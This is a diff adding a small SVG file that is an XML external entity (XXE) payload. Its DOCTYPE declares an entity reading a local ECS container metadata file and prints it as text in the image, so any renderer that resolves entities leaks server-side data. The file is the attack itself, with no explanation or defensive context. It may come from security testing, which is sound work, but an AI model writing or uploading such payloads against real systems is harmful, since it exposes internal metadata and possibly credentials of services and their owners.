@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///opt/ecs/metadata/f6fc3b32-2670-4e0c-9b67-e3b3932c68ca/ecs-container-metadata.json">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="30000" height="90">
+<rect width="30000" height="90" fill="white"/>
+<text x="4" y="50" font-size="18" font-family="monospace" fill="black">&xxe;</text>
+</svg>
